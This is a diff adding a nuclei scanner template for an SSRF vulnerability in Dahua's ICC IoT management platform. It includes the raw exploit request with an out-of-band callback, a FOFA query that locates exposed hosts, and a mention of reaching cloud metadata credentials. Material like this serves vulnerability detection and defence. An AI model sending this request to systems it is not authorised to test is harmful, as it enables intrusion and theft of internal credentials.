@@ -1,0 +1,40 @@
+id: dahua-icc-mas-conn-ssrf
+
+info:
+  name: 大华ICC智能物联综合管理平台 mas_conn SSRF 漏洞
+  author: Tjpan
+  severity: high
+  description: |
+    大华ICC智能物联综合管理平台 /evo-apigw/evo-cascade/mas/conn 接口在处理
+    masIp / masPort 参数时未对目标地址做充分校验，攻击者可构造请求使服务端
+    向内网或外网任意地址发起连接，造成服务端请求伪造（SSRF）。利用该漏洞可
+    探测内网服务、攻击内网系统，或结合云元数据接口（如 169.254.169.254）获取
+    敏感凭据。本模板使用 nuclei 内置 interactsh 反连平台，通过 DNS 回调验证
+    SSRF 是否生效，无需依赖响应体回显。
+  classification:
+    cwe-id:
+      - 918
+  tags: ssrf, dahua, icc, mas-conn, oast
+  metadata:
+    fofa-query: body="static/qwebchannel.js" && body="/*客户端会小于800*/"
+    product: 大华ICC智能物联综合管理平台
+    vendor: Dahua
+
+http:
+  - raw:
+      - |
+        POST /evo-apigw/evo-cascade/mas/conn HTTP/1.1
+        Host: {{Hostname}}
+        Accept: */*
+        Accept-Encoding: gzip, deflate
+        Connection: keep-alive
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.3
+
+        {"masPort":"80","masIp":"{{interactsh-url}}"}
+
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
